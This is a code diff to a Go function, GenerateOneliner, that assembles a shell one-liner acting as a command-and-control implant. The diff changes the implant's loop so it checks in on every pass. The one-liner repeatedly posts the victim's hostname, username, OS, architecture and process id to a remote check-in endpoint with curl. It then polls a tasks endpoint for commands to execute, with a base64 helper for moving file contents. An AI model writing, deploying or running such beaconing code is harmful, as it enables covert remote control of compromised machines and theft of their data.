@@ -130,14 +130,12 @@ func GenerateOneliner(in OnelinerInput) (string, error) {
 			`SID="";SL=5;`+
 			`b64w(){ (base64 -w0 "$1" 2>/dev/null||base64 "$1" 2>/dev/null||base64 < "$1")|tr -d "\\n"; };`+
 			`while :;do `+
-			`if [ -z "$SID" ];then `+
 			`BODY="{\"uuid\":\"\",\"hostname\":\"$HN\",\"username\":\"$UN\",\"os\":\"$OS\",\"arch\":\"$AR\",\"pid\":$$}";`+
 			`R=$(curl -fsS -m 15 -H "$H" -H "X-Session-Token: $ST" -H "Content-Type: application/json" -X POST "$URL/check_in" -d "$BODY" 2>/dev/null)||{ sleep 10;continue; };`+
 			`SID=$(printf %%s "$R"|sed -n "s/.*\"session_id\":\"\([^\"]*\)\".*/\\1/p"|head -1);`+
 			`SL=$(printf %%s "$R"|sed -n "s/.*\"next_sleep\":\([0-9][0-9]*\).*/\\1/p"|head -1);`+
 			`case "$SL" in *[!0-9]*|"")SL=5;; esac;[ "$SL" -lt 5 ]&&SL=5;[ "$SL" -gt 300 ]&&SL=300;`+
 			`[ -n "$SID" ]||{ sleep 10;continue; };`+
-			`fi;`+
 			`T=$(curl -fsS -m 15 -H "$H" -H "X-Session-Token: $ST" -H "Accept: application/json" "$URL/tasks?session_id=$SID" 2>/dev/null)||{ sleep 5;continue; };`+
 			`while IFS="|" read -r TID TT TP TC;do `+
 			`[ -n "$TID" ]||continue;`+
